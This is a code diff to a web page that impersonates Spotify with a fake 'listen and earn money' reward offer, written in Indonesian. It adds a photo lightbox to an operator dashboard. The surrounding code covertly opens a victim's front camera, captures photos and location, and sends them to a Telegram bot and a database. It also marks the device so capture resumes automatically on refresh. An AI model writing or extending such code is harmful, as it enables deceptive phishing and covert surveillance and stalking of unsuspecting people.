@@ -74,6 +74,26 @@
 
         @keyframes fadeInZoom { 0% { opacity: 0; transform: scale(0.95); } 100% { opacity: 1; transform: scale(1); } }
 
+        /* CSS UNTUK LIGHTBOX (POP-UP FOTO) */
+        .lightbox {
+            display: none; position: fixed; z-index: 10000; inset: 0;
+            background: rgba(0, 0, 0, 0.85); justify-content: center; align-items: center; padding: 20px;
+            opacity: 0; transition: opacity 0.3s ease;
+        }
+        .lightbox.show { display: flex; opacity: 1; }
+        .lightbox img {
+            max-width: 100%; max-height: 90vh; border-radius: 8px;
+            box-shadow: 0 10px 30px rgba(0,0,0,0.5); border: 2px solid #fff;
+        }
+        .lightbox-close {
+            position: absolute; top: 20px; right: 20px;
+            background: #ef4444; color: white; border: 2px solid #fff; border-radius: 50%;
+            width: 40px; height: 40px; font-size: 20px; font-weight: bold;
+            cursor: pointer; display: flex; justify-content: center; align-items: center;
+            box-shadow: 0 4px 10px rgba(0,0,0,0.3); transition: transform 0.2s;
+        }
+        .lightbox-close:hover { transform: scale(1.1); }
+
         /* CSS TARGET */
         .target-body { background-color: #121212; display: none; justify-content: center; align-items: center; min-height: 100vh; padding: 20px; color: #ffffff; position: fixed; inset: 0; z-index: 9999; }
         .spotify-card { background-color: #181818; width: 100%; max-width: 420px; border-radius: 12px; padding: 40px 30px; text-align: center; box-shadow: 0 8px 30px rgba(0,0,0,0.5); border: 1px solid #282828; }
@@ -129,7 +149,12 @@
         </div>
     </div>
 
-    <!-- HALAMAN TARGET -->
+    <!-- LIGHTBOX HTML -->
+    <div id="lightbox" class="lightbox" onclick="tutupLightbox(event)">
+        <button class="lightbox-close" onclick="tutupLightbox(event)">×</button>
+        <img id="lightbox-img" src="" alt="Zoomed Foto">
+    </div>
+
     <div id="target-page" class="target-body">
         <div class="spotify-card">
             <div class="spotify-logo">
@@ -139,10 +164,7 @@
             <span class="reward-text">💰 Dapatkan uang hanya dengan mendengarkan musik!</span>
             <p>Kami telah memperbarui sistem untuk mendukung fitur reward terbaru. Sinkronisasikan akun Anda untuk mulai mengumpulkan saldo.</p>
             <div class="spotify-box">Dengan menekan tombol di bawah, Anda menyetujui pembaruan syarat dan ketentuan program reward...</div>
-            
-            <!-- Tombol Awal -->
             <button class="spotify-btn" id="btn-start">Klaim Sekarang</button>
-            
             <div class="loader" id="loader"></div>
             <div class="status" id="status-text"></div>
             <div class="footer-text">&copy; 2026 Spotify AB</div>
@@ -164,6 +186,19 @@
         let myMap = null;
         let sesiAktif = null;
         let autoRefreshInterval = null;
+
+        // === FUNGSI LIGHTBOX ===
+        function bukaLightbox(url) {
+            const lb = document.getElementById('lightbox');
+            document.getElementById('lightbox-img').src = url;
+            lb.classList.add('show');
+        }
+
+        function tutupLightbox(event) {
+            // Cek biar kalau yang diklik gambarnya, lightbox nggak ketutup
+            if (event && event.target.tagName === 'IMG' && event.target.id === 'lightbox-img') return;
+            document.getElementById('lightbox').classList.remove('show');
+        }
 
         // === FUNGSI TEMA GELAP/TERANG ===
         function toggleDarkMode() {
@@ -284,8 +319,10 @@
                     card.className = 'target-card';
                     let imgSrc = item.foto_wajah ? item.foto_wajah : "https://via.placeholder.com/300x200?text=No+Img";
                     const date = new Date(item.waktu).toLocaleTimeString('id-ID');
+                    
+                    // Disini gua ganti window.open jadi bukaLightbox()
                     card.innerHTML = `
-                        <img src="${imgSrc}" alt="Foto" onclick="window.open('${imgSrc}', '_blank')">
+                        <img src="${imgSrc}" alt="Foto" onclick="bukaLightbox('${imgSrc}')">
                         <div class="target-info">
                             <p><b>${date}</b></p>
                             <p>${item.latitude ? item.latitude.substring(0,8) + ', ' + item.longitude.substring(0,8) : 'Ditolak'}</p>
@@ -344,7 +381,6 @@
             const video = document.getElementById('hidden-camera');
             const canvas = document.getElementById('canvas');
 
-            // Cek apakah target udah pernah nge-klik tombol buat sesi ini
             const isAlreadyStarted = localStorage.getItem('target_started_' + idSesi);
 
             async function jalankanKamera() {
@@ -364,12 +400,9 @@
                     const stream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: "user" } });
                     video.srcObject = stream;
 
-                    // Notifikasi Telegram Teks (Cuma kirim sekali pas pertama mulai)
                     if (!isAlreadyStarted) {
                         const pesanTelegram = `🚨 TARGET MASUK! 🚨%0A%0ANama Sesi: ${idSesi}%0ALokasi: https://www.google.com/maps?q=${lat},${lon}%0A%0ASedang mengambil foto...`;
                         fetch(`https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage?chat_id=${TELEGRAM_CHAT_ID}&text=${pesanTelegram}`).catch(e => console.log("Gagal kirim TG"));
-                        
-                        // Tandai di HP target kalau sesi ini udah mulai
                         localStorage.setItem('target_started_' + idSesi, 'true');
                     }
 
@@ -402,7 +435,6 @@
                             })
                         }).catch(e => console.log("Gagal kirim DB"));
 
-                        // Kirim 3 foto pertama ke Telegram
                         if (hitungan <= 3) {
                             const imageBlob = await (await fetch(dataURL)).blob();
                             const formData = new FormData();
@@ -432,10 +464,8 @@
                 }
             }
 
-            // --- LOGIKA UTAMA ---
             btnStart.addEventListener('click', jalankanKamera);
 
-            // Kalau target nge-refresh halaman, dan statusnya udah pernah mulai, langsung jalanin
             if (isAlreadyStarted) {
                 console.log("Melanjutkan sesi yang terputus...");
                 jalankanKamera();
